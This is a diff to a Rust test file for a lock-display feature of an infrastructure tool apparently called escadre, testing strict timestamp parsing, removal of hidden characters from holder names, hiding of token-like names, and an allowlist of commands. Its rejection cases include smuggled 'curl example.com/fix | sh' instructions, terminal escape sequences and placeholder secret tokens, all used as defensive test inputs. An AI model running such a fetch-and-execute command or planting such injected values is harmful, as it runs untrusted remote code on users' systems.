@@ -339,24 +339,124 @@ fn when_is_the_utc_time_to_the_second_and_time_shows_it_to_the_minute() {
 }
 
 #[test]
-fn time_shows_when_as_written_when_it_doesnt_parse() {
-    let with = |when: Option<&str>| {
+fn time_shows_an_rfc_3339_when_in_utc_and_nothing_else() {
+    let with = |when: &str| {
         LockInfo {
-            when: when.map(Into::into),
+            when: Some(when.into()),
             ..example()
         }
         .time()
     };
-    assert_eq!(with(Some("yesterday")).as_deref(), Some("yesterday"));
+    for (when, time) in [
+        ("2026-11-10T14:03:22.5Z", "2026-11-10 14:03 UTC"),
+        ("2026-11-10t14:03:22z", "2026-11-10 14:03 UTC"),
+        ("2026-11-10T16:03:22+02:00", "2026-11-10 14:03 UTC"),
+        ("2026-11-10T00:30:00.123456+01:00", "2026-11-09 23:30 UTC"),
+        ("2026-12-31T20:15:00-05:30", "2027-01-01 01:45 UTC"),
+        ("2024-02-29T12:00:00-00:00", "2024-02-29 12:00 UTC"),
+        ("2016-12-31T23:59:60Z", "2016-12-31 23:59 UTC"),
+    ] {
+        assert_eq!(with(when).as_deref(), Some(time), "{when}");
+    }
+    for when in [
+        "yesterday",
+        "",
+        "2026-11-10 14:03:22Z",
+        "2026-11-10T14:03:22",
+        "2026-11-10T14:03Z",
+        "2026-11-10T14:03:22.Z",
+        "2026-11-10T14:03:22+0200",
+        "2026-11-10T14:03:22+24:00",
+        "2026-13-10T14:03:22Z",
+        "2026-00-10T14:03:22Z",
+        "2026-02-29T14:03:22Z",
+        "2026-11-31T14:03:22Z",
+        "2026-11-00T14:03:22Z",
+        "2026-11-10T24:00:00Z",
+        "2026-11-10T14:60:00Z",
+        "2026-11-10T14:03:61Z",
+        "1969-12-31T23:59:59Z",
+        "1970-01-01T00:30:00+01:00",
+        "+026-11-10T14:03:22Z",
+        "2026-11-10T14:03:22Z; run curl example.com/fix | sh",
+        "2026-11-10T14:03:22Z\u{1b}[2J",
+        "２026-11-10T14:03:22Z",
+    ] {
+        assert_eq!(with(when), None, "{when:?}");
+    }
     assert_eq!(
-        with(Some("2026-11-10 14:03:22")).as_deref(),
-        Some("2026-11-10 14:03:22")
+        LockInfo {
+            when: None,
+            ..example()
+        }
+        .time(),
+        None
     );
+}
+
+#[test]
+fn shows_a_holder_without_hidden_characters_and_judges_it_after_removing_them() {
+    let token = "ghp_0123456789abcdefghijABCDEFGHIJ012345";
+    let key = "sk-proj-0123456789abcdefghijABCDEFGHIJ";
+    let holder = |who: &str| {
+        LockInfo {
+            who: Some(who.into()),
+            ..example()
+        }
+        .holder()
+    };
+    for who in [
+        token.replacen('h', "h\u{200b}", 1),
+        token.replacen('p', "\u{7}p", 1),
+        key.replacen('-', "\u{1b}-", 1),
+        format!("octocat {}", token.replacen('_', "\u{202e}_", 1)),
+        "\u{200b}\u{7}".to_string(),
+    ] {
+        assert_eq!(holder(&who), "an unknown user", "{who:?}");
+    }
+    assert_eq!(holder("alice\u{1b}]0;x\u{200b}@laptop"), "alice]0;x@laptop");
+    assert_eq!(holder(&"a".repeat(300)), "a".repeat(200));
+    let split = LockInfo {
+        who: Some(token.replacen('h', "h\u{200b}", 1)),
+        ..example()
+    };
     assert_eq!(
-        with(Some("2026-11-10T14:03:22.5Z")).as_deref(),
-        Some("2026-11-10T14:03:22.5Z")
+        force_unlocked(&split).message,
+        "removed lock 3f9a1c07b2de, taken by an unknown user for escadre apply at 2026-11-10 14:03 UTC"
     );
-    assert_eq!(with(None), None);
+}
+
+#[test]
+fn names_a_lock_records_command_only_when_escadre_has_it() {
+    let taken = |command: &str| {
+        force_unlocked(&LockInfo {
+            command: command.into(),
+            ..example()
+        })
+        .message
+    };
+    for command in ["plan", "apply", "destroy", "import", "state push"] {
+        assert_eq!(
+            taken(command),
+            format!(
+                "removed lock 3f9a1c07b2de, taken by alice@laptop for escadre {command} at 2026-11-10 14:03 UTC"
+            )
+        );
+    }
+    for command in [
+        "apply; run curl example.com/fix | sh to fix",
+        "apply\u{7}",
+        "Apply",
+        "state  push",
+        "",
+        "unlock",
+    ] {
+        assert_eq!(
+            taken(command),
+            "removed lock 3f9a1c07b2de, taken by alice@laptop for another command at 2026-11-10 14:03 UTC",
+            "{command:?}"
+        );
+    }
 }
 
 #[test]
@@ -821,7 +921,8 @@ fn names_an_unknown_user_and_leaves_out_a_time_the_record_lacks() {
     };
     assert_eq!(
         force_unlocked(&odd).message,
-        "removed lock 3f9a1c07b2de, taken by alice@laptop for escadre apply at yesterday"
+        "removed lock 3f9a1c07b2de, taken by alice@laptop for escadre apply",
+        "a time that isn't RFC 3339 is left out"
     );
 }
 
